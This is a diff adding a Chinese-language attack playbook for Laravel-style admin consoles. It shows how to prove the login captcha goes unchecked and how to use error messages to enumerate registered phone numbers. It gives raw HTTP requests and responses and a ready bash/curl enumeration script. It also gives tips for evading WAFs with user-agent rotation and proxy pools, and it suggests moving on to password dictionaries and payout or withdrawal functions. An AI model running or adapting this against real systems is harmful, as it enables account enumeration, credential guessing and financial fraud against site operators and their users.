@@ -1,0 +1,104 @@
+# Laravel 控制台登录验证码不校验 + 手机号枚举 oracle
+
+## 前置条件
+- 目标为 Laravel 系控制台（Cookie 名形如 `XSRF-TOKEN` + `<APP_NAME>_session`），登录页含内联 `_token`。
+- 无需任何凭证，匿名可达。
+- 必须先拿到 CSRF `_token` 并保持 Cookie，否则 POST 会 419。
+
+## 步骤 1：取 CSRF token 与会话
+```http
+GET /login HTTP/2
+Host: $HOST
+User-Agent: $ARTEX_UA
+
+-->
+HTTP/2 200
+Set-Cookie: PHPSESSID=XXXXXXXXXXXXXXXXXXXXXXXXXX
+<body> 内联脚本：_token: '<TOKEN>'
+```
+
+## 步骤 2：确认设计上存在图形验证码环节
+```http
+POST /captcha HTTP/2
+Host: $HOST
+X-Requested-With: XMLHttpRequest
+Content-Type: application/x-www-form-urlencoded
+Cookie: PHPSESSID=XXXXXXXXXXXXXXXXXXXXXXXXXX
+
+_token=<TOKEN>
+-->
+{"code":0,"msg":"操作成功","data":{"url":{"sensitive":false,"key":"eyJpdiI6ImV2SFJqbzVuZEMwN1cySW5mTkk0OFE9PSIs...","_t":"..."}}}
+```
+`data.url.key` 即登录时随包提交的 `captcha_key`。
+
+## 步骤 3：核心探针——验证码为空
+```http
+POST /login HTTP/2
+Host: $HOST
+X-Requested-With: XMLHttpRequest
+Referer: https://$HOST/login
+Content-Type: application/x-www-form-urlencoded
+Cookie: PHPSESSID=XXXXXXXXXXXXXXXXXXXXXXXXXX
+
+mobile=13800138000&password=XXXXXXXX&captcha_code=&captcha_key=<步骤2 key>&_token=<TOKEN>
+-->
+{"code":-1,"msg":"手机号未注册","data":{}}
+```
+若这里回的是「验证码不能为空/验证码错误」，则验证码有效，本条不成立。
+
+## 步骤 4：核心探针——验证码填错
+```http
+POST /login （同步骤3，仅改 captcha_code=zzzz）
+-->
+{"code":-1,"msg":"手机号未注册","data":{}}
+```
+错误验证码同样零拦截 → 验证码形同虚设（对照成立）。
+
+## 步骤 5：确认业务校验顺序（验证码已被跳过）
+```http
+POST /login （mobile=abc）
+-->
+{"code":-1,"msg":"手机号格式错误","data":{}}
+```
+
+## 步骤 6：手机号存在性枚举
+同一接口换 mobile，按 `msg` 分类：
+- `手机号未注册` → 该手机号未开通控制台账号
+- `密码错误` / 类似 → **命中已注册手机号**（可继续口令字典）
+- `手机号格式错误` → 参数问题
+
+```bash
+# 最小枚举脚本（bash + curl + jq）
+HOST=console.target88.example.com
+UA='Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/203.0.113.145 Safari/537.36'
+JAR=/tmp/cj.txt; rm -f $JAR
+TOKEN=$(curl -s -c $JAR "https://$HOST/login" | grep -oP "_token:\s*'\K[^']+")
+KEY=$(curl -s -b $JAR -c $JAR -H "X-Requested-With: XMLHttpRequest" \
+ --data "_token=$TOKEN" "https://$HOST/captcha" | jq -r '.data.url.key')
+while read M; do
+ R=$(curl -s -b $JAR -c $JAR "https://$HOST/login" \
+ -H "X-Requested-With: XMLHttpRequest" -H "Referer: https://$HOST/login" \
+ --data "mobile=$M&password=$PASS&captcha_code=&captcha_key=$KEY&_token=$TOKEN")
+ echo "$M $R"
+ sleep 0.5
+done < mobiles.txt
+```
+
+## 判据汇总
+| 现象 | 结论 |
+|-|-|
+| 空 captcha_code 返回手机号类业务错误 | 验证码未校验，漏洞成立 |
+| captcha_code=随机串返回同上 | 同上，二次确认 |
+| mobile=abc → 「格式错误」 | 业务校验顺序 = 手机号 → 注册状态，验证码不在链路里 |
+| msg 区分「未注册 / 密码错误」 | 存在性 oracle，可用于枚举与在线口令校验 |
+| GET /dashboard → 302 /login | 登录口是唯一门禁，拿下会话即拿下面板 |
+
+## 失败常见原因
+1. `419 Page Expired`：`_token` 与 Cookie 不配套 / Cookie 未持久化。
+2. 返回「验证码错误」类文案：目标已修复或缺 `captcha_key`。
+3. 参数名不一致：部分实现为 `captcha`/`code`/`verify_code`，抓前端 JS 确认。
+4. 账号锁定/限速：先小样本（3~5 次）测频率与是否有「尝试次数剩余」提示，再决定并发。
+5. WAF 拦 UA/频率：换 UA、降速、走代理池。
+
+## 局限
+本项只证明「验证码不校验 + 可枚举」，未命中已注册手机号即未取得后台会话；后续应把枚举结果接到口令字典 + 后台功能面（如代付/提现/商户配置）继续推进。
